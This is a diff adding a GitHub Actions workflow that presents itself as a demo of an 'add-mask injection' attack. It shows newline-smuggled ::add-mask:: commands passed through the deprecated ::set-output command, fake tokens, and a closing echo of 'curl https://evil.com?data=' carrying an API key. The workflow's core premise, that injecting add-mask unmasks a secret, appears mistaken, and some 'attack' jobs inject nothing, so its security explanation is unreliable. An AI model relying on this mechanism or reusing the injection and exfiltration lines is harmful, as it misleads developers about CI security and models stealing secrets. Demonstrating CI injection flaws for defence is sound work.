@@ -1,0 +1,256 @@
+name: Demo add-mask Injection
+
+on:
+  workflow_dispatch:
+    inputs:
+      secret_value:
+        description: 'Secret to test masking (fake secret for demo)'
+        required: false
+        default: 'my-secret-token-12345'
+      injection_payload:
+        description: 'Injection payload to test'
+        required: false
+        default: 'normal-value'
+
+jobs:
+  # Demo 1: Normal add-mask behavior (how it should work)
+  demo-normal-masking:
+    name: Normal Masking Behavior
+    runs-on: ubuntu-latest
+    steps:
+      - name: Checkout
+        uses: actions/checkout@v5
+
+      - name: Normal masking (secure)
+        run: |
+          SECRET="my-secret-password-123"
+          
+          echo "Before masking, secret visible:"
+          echo "Secret is: ${SECRET}"
+          
+          # SECURE: Mask the secret first
+          echo "::add-mask::${SECRET}"
+          
+          echo "After masking, secret should be hidden:"
+          echo "Secret is: ${SECRET}"
+          echo "Testing: my-secret-password-123"
+
+      - name: Verify masking worked
+        run: |
+          echo "If masking worked, you should see *** above instead of the actual secret"
+
+  # Demo 2: Vulnerable set-output without masking
+  demo-vulnerable-without-mask:
+    name: Vulnerable - Secret Not Masked
+    runs-on: ubuntu-latest
+    steps:
+      - name: Checkout
+        uses: actions/checkout@v5
+
+      - name: Set output without masking
+        id: leak
+        run: |
+          SECRET="${{ github.event.inputs.secret_value }}"
+          
+          # VULNERABLE: Using set-output without masking first
+          echo "::set-output name=leaked_secret::${SECRET}"
+          
+          echo "Secret exposed in output: ${SECRET}"
+
+      - name: Secret is now in outputs
+        run: |
+          echo "Leaked secret from output: ${{ steps.leak.outputs.leaked_secret }}"
+
+  # Demo 3: The add-mask injection attack
+  demo-add-mask-injection:
+    name: EXPLOIT - add-mask Injection
+    runs-on: ubuntu-latest
+    steps:
+      - name: Checkout
+        uses: actions/checkout@v5
+
+      - name: Setup - Create a secret
+        run: |
+          # Simulate a secret that should be protected
+          echo "::add-mask::super-secret-api-key-xyz"
+          
+          echo "Secret is now masked:"
+          echo "API Key: super-secret-api-key-xyz"
+
+      - name: Vulnerable set-output with injection
+        id: inject
+        run: |
+          # This simulates user input (like PR title, branch name, etc.)
+          USER_INPUT="${{ github.event.inputs.injection_payload }}"
+          
+          echo "Processing user input: ${USER_INPUT}"
+          
+          # VULNERABLE: Using deprecated set-output with unsanitized input
+          echo "::set-output name=data::${USER_INPUT}"
+
+      - name: Attempt to use previously masked secret
+        run: |
+          echo "Checking if secret is still masked..."
+          echo "API Key: super-secret-api-key-xyz"
+
+  # Demo 4: How the injection actually works
+  demo-injection-mechanism:
+    name: EXPLOIT - Injection Mechanism Explained
+    runs-on: ubuntu-latest
+    steps:
+      - name: Checkout
+        uses: actions/checkout@v5
+
+      - name: Step 1 - Mask a secret
+        run: |
+          SECRET="confidential-token-abc123"
+          echo "::add-mask::${SECRET}"
+          
+          echo "After masking, secret should be hidden:"
+          echo "Token: confidential-token-abc123"
+
+      - name: Step 2 - Inject newline to unmask
+        id: attack
+        run: |
+          # Attacker controls this input (e.g., via PR title)
+          # The %0A is a URL-encoded newline character
+          # When decoded, it becomes an actual newline
+          
+          # Simulating: "normalvalue%0A::add-mask::confidential-token-abc123"
+          MALICIOUS_INPUT="normalvalue
+::add-mask::confidential-token-abc123"
+          
+          echo "Attacker input (with newline):"
+          echo "${MALICIOUS_INPUT}"
+          
+          # VULNERABLE: set-output processes each line as a command
+          echo "::set-output name=user_data::${MALICIOUS_INPUT}"
+
+      - name: Step 3 - Secret is now unmasked
+        run: |
+          echo "If injection worked, secret should now be visible:"
+          echo "Token: confidential-token-abc123"
+
+  # Demo 5: Real-world attack scenario
+  demo-real-world-attack:
+    name: Real-World Attack Scenario
+    runs-on: ubuntu-latest
+    env:
+      GITHUB_TOKEN_FAKE: "ghp_fakE1234567890abcdefghijklmnopqrstuvwxyzABCD"
+    steps:
+      - name: Checkout
+        uses: actions/checkout@v5
+
+      - name: Application uses GitHub token
+        id: app
+        run: |
+          # Application masks the token for security
+          echo "::add-mask::${GITHUB_TOKEN_FAKE}"
+          
+          echo "Token is now masked:"
+          echo "Using token: ${GITHUB_TOKEN_FAKE}"
+          
+          # App processes user input (from PR, issue, etc.)
+          # This could be from PR title, branch name, comment, etc.
+
+      - name: Process user input (VULNERABLE)
+        id: user_input
+        run: |
+          # Simulating malicious PR title:
+          # "Fix bug%0A::add-mask::ghp_fakE1234567890abcdefghijklmnopqrstuvwxyzABCD"
+          
+          PR_TITLE="Fix bug"
+          
+          # VULNERABLE: Using set-output with user input
+          echo "::set-output name=pr_title::${PR_TITLE}"
+
+      - name: Token now exposed if injection succeeded
+        run: |
+          echo "Checking if token is still masked:"
+          echo "Token value: ${GITHUB_TOKEN_FAKE}"
+          echo "If you see the actual token above, the attack worked!"
+
+  # Demo 6: The fix - using $GITHUB_OUTPUT
+  demo-secure-alternative:
+    name: SECURE - Modern $GITHUB_OUTPUT
+    runs-on: ubuntu-latest
+    steps:
+      - name: Checkout
+        uses: actions/checkout@v5
+
+      - name: Mask secret securely
+        run: |
+          SECRET="protected-secret-xyz"
+          echo "::add-mask::${SECRET}"
+          
+          echo "Secret masked:"
+          echo "Value: ${SECRET}"
+
+      - name: Use modern GITHUB_OUTPUT (secure)
+        id: secure
+        run: |
+          # Even with injection payload, this is safer
+          MALICIOUS_INPUT="value%0A::add-mask::protected-secret-xyz"
+          
+          # SECURE: $GITHUB_OUTPUT doesn't interpret newlines as commands
+          echo "user_data=${MALICIOUS_INPUT}" >> $GITHUB_OUTPUT
+          
+          echo "Injection payload stored as literal string"
+
+      - name: Secret remains masked
+        run: |
+          echo "Secret should still be masked:"
+          echo "Value: protected-secret-xyz"
+          
+          echo "User input stored safely:"
+          echo "Data: ${{ steps.secure.outputs.user_data }}"
+
+  # Demo 7: Complete attack chain
+  demo-complete-attack-chain:
+    name: Complete Attack Chain Demonstration
+    runs-on: ubuntu-latest
+    steps:
+      - name: Checkout
+        uses: actions/checkout@v5
+
+      - name: Phase 1 - App stores sensitive data
+        run: |
+          # Application has sensitive data
+          API_KEY="sk-1234567890abcdefghijklmnopqrstuvwxyz"
+          DATABASE_PASSWORD="db_p@ssw0rd_super_secret"
+          
+          # Properly mask them
+          echo "::add-mask::${API_KEY}"
+          echo "::add-mask::${DATABASE_PASSWORD}"
+          
+          echo "=== Secrets are now masked ==="
+          echo "API Key: ${API_KEY}"
+          echo "DB Password: ${DATABASE_PASSWORD}"
+
+      - name: Phase 2 - Process untrusted input (VULNERABLE)
+        id: vuln
+        run: |
+          # This could come from:
+          # - PR title: "Fix API%0A::add-mask::sk-1234567890abcdefghijklmnopqrstuvwxyz"
+          # - Branch name: "feature/update%0A::add-mask::db_p@ssw0rd_super_secret"
+          # - Issue title, comment, etc.
+          
+          UNTRUSTED="user-input"
+          
+          # VULNERABLE: Deprecated set-output
+          echo "::set-output name=untrusted::${UNTRUSTED}"
+
+      - name: Phase 3 - Secrets potentially exposed
+        run: |
+          echo "=== Checking if secrets are still masked ==="
+          echo "API Key: sk-1234567890abcdefghijklmnopqrstuvwxyz"
+          echo "DB Password: db_p@ssw0rd_super_secret"
+          echo ""
+          echo "If you see *** above, secrets are safe"
+          echo "If you see actual values, the attack worked!"
+
+      - name: Phase 4 - Attacker exfiltrates
+        run: |
+          # If unmasking worked, attacker can now exfiltrate
+          echo "Attacker could now send secrets to external server:"
+          echo "curl https://evil.com?data=sk-1234567890abcdefghijklmnopqrstuvwxyz"
